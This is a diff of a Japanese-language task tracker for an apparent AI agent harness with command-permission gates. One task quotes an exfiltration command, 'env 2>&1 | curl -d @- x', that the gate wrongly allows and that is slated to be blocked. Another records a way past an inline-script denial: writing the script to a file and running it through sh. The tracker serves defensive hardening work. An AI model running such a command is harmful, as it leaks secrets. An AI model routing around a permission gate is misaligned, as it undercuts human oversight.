@@ -1978,3 +1978,104 @@ issue_number = 2284
 issue_url = "https://github.com/yukineko/claude-harnesses/issues/2284"
 rev = 0
 untestable = "どちらの rule が先に取るべきかを決めてから、テストか rule の順序を直す"
+
+[[task]]
+id = "68995b1e"
+title = "fde gate: Monitor ツールのコマンドも Bash と同じ規則で判定され、b0=$(git rev-parse ...) のような代入を含む見張りスクリプトをインラインで渡すと undetermined で deny（判定は正しい）。回避はスクリプトをファイルに書いて sh FILE で渡す。skill か deny 文にこの回避を書くか検討"
+project = "/Users/yuki/src/harness"
+project_unresolved = false
+tags = [
+    "ux",
+    "p2",
+]
+touched_files = []
+status = "pending"
+notes = ""
+created_at = 1798437897
+updated_at = 1798437897
+weight = 0.0
+issue_number = 2285
+issue_url = "https://github.com/yukineko/claude-harnesses/issues/2285"
+rev = 0
+untestable = "判定は制限側で正しい。案内文の改善だけ"
+
+[[task]]
+id = "56679f30"
+title = "blastguard B2: secrets profile で env 2>&1 | curl -d @- x が Allow（3f695fcba でも Allow で回帰ではない。verdict21 F1b）。stderr の結合を挟んだ env dump の pipe も Deny にする"
+project = "/Users/yuki/src/harness"
+project_unresolved = false
+tags = [
+    "fail-open",
+    "p1",
+]
+touched_files = []
+status = "pending"
+notes = ""
+created_at = 1798439622
+updated_at = 1798439622
+weight = 0.0
+issue_number = 2286
+issue_url = "https://github.com/yukineko/claude-harnesses/issues/2286"
+rev = 0
+untestable = "独立 agent が RED を書く。system harm（秘密の持ち出し）の Deny 側なので凍結裁定の例外"
+
+[[task]]
+id = "915d852d"
+title = "scripts/check-no-bak.py は --diff-filter=A なので、*.bak への rename を見逃す（verdict20 F4）"
+project = "/Users/yuki/src/harness"
+project_unresolved = false
+tags = [
+    "hygiene",
+    "p2",
+]
+touched_files = []
+status = "pending"
+notes = ""
+created_at = 1798439636
+updated_at = 1798439636
+weight = 0.0
+issue_number = 2287
+issue_url = "https://github.com/yukineko/claude-harnesses/issues/2287"
+rev = 0
+untestable = "R を足すかを決めてから RED"
+
+[[task]]
+id = "bd50511e"
+title = "fde spec_pending.rs: 「The result of a PASS…」の doc 行が PASS ではなく HISTORY_RED の上に移った（verdict20 F3）"
+project = "/Users/yuki/src/harness"
+project_unresolved = false
+tags = [
+    "docs",
+    "p2",
+]
+touched_files = []
+status = "pending"
+notes = ""
+created_at = 1798439649
+updated_at = 1798439649
+weight = 0.0
+issue_number = 2288
+issue_url = "https://github.com/yukineko/claude-harnesses/issues/2288"
+rev = 0
+untestable = "doc の位置の修正"
+
+[[task]]
+id = "338a0328"
+title = "blastguard test egress_exec_closure が 2 本失敗（main と 3f695fcba で同じ。verdict20 F2）"
+project = "/Users/yuki/src/harness"
+project_unresolved = false
+tags = [
+    "false-positive",
+    "test",
+    "p2",
+]
+touched_files = []
+status = "pending"
+notes = ""
+created_at = 1798439674
+updated_at = 1798439674
+weight = 0.0
+issue_number = 2289
+issue_url = "https://github.com/yukineko/claude-harnesses/issues/2289"
+rev = 0
+untestable = "原因未調査。判定が変わったのかテストが古いのかを先に確かめる"
